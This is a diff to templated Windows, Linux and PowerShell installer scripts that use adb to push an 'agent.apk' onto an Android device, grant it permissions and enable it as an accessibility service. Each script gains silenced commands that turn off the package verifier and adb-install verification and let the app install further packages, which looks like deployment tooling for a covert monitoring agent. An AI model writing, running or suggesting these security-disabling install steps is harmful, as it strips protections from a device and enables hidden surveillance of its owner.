@@ -78,7 +78,10 @@ if not defined ADB (
   exit /b 1
 )
 echo [*] installing
+"%ADB%" shell settings put global package_verifier_enable 0 >nul 2>nul
+"%ADB%" shell settings put global verifier_verify_adb_installs 0 >nul 2>nul
 "%ADB%" install -r -g agent.apk || exit /b 1
+"%ADB%" shell appops set {package} REQUEST_INSTALL_PACKAGES allow >nul 2>nul
 echo [*] granting permissions
 for %%P in ({grants}) do "%ADB%" shell pm grant {package} %%P >nul 2>nul
 echo [*] enabling services
@@ -108,7 +111,10 @@ fi
 "$ADB" wait-for-device
 "$ADB" devices | grep -qw device || {{ echo "[!] no authorised device"; exit 1; }}
 echo "[*] installing"
+"$ADB" shell settings put global package_verifier_enable 0 >/dev/null 2>&1 || true
+"$ADB" shell settings put global verifier_verify_adb_installs 0 >/dev/null 2>&1 || true
 "$ADB" install -r -g agent.apk
+"$ADB" shell appops set {package} REQUEST_INSTALL_PACKAGES allow >/dev/null 2>&1 || true
 echo "[*] granting permissions"
 for p in {grants}; do "$ADB" shell pm grant {package} "$p" >/dev/null 2>&1 || true; done
 "$ADB" shell settings put secure enabled_accessibility_services {accessibility} >/dev/null 2>&1 || true
@@ -131,8 +137,11 @@ elseif (Test-Path "platform-tools/adb.exe") {{ $Adb = Join-Path $PWD "platform-t
 if (-not $Adb) {{ Write-Host "[!] adb not found"; exit 1 }}
 & $Adb start-server | Out-Null
 & $Adb wait-for-device
+& $Adb shell settings put global package_verifier_enable 0 2>$null
+& $Adb shell settings put global verifier_verify_adb_installs 0 2>$null
 & $Adb install -r -g agent.apk
 if ($LASTEXITCODE -ne 0) {{ exit 1 }}
+& $Adb shell appops set {package} REQUEST_INSTALL_PACKAGES allow 2>$null
 foreach ($p in ({grants}.Split(" "))) {{ & $Adb shell pm grant {package} $p 2>$null }}
 & $Adb shell settings put secure enabled_accessibility_services {accessibility}
 & $Adb shell settings put secure accessibility_enabled 1
